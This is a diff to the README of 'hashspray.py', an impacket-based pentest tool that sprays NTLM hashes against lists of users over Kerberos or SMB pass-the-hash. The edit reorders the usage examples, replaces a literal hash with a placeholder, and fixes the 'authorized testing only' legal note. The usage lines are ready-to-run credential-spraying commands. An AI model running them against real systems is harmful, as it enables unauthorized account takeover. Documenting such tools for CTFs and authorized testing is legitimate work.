@@ -62,14 +62,17 @@ impacket clone, `PYTHONPATH=/path/to/impacket python3 hashspray.py ...` works to
 ## Usage
 
 ```bash
-# standalone box / local accounts (SMB pass-the-hash, auto-detected)
-python3 hashspray.py 10.129.164.185 -u users.txt -H 459320e2885c6152b2c356d1dde397de
-
 # domain controller (Kerberos; clock skew handled automatically)
-python3 hashspray.py 10.10.10.10 -d corp.local -u users.txt -H <nthash> -o hits.txt
+python3 hashspray.py 10.10.10.10 -d corp.local -u users.txt -H <nthash>
+
+# standalone box / local accounts (SMB pass-the-hash)
+python3 hashspray.py 10.129.164.185 -u users.txt -H <nthash> -m smb
 
 # -H also accepts a file of hashes (spray many hashes against many users)
-python3 hashspray.py 10.10.10.10 -d corp.local -H secretsdump.txt -u users.txt -t 10
+python3 hashspray.py 10.10.10.10 -d corp.local -u users.txt -H hashes.txt
+
+# you can specify the number of threads with -t
+python3 hashspray.py 10.10.10.10 -d corp.local -u users.txt -H hashes.txt -t 10
 ```
 
 `-H` is either a single hash or a path to a file of hashes: if the value is an
@@ -101,6 +104,6 @@ domain's bad-password threshold. On CTF boxes this is rarely an issue.
 
 ## Legal
 
-For authorized testing only — CTFs, HackTheBox, and engagements you have
+For authorized testing only — CTFs, Hack The Box, and engagements you have
 permission to run. Don't point it at anything you don't own or aren't cleared
 to test.
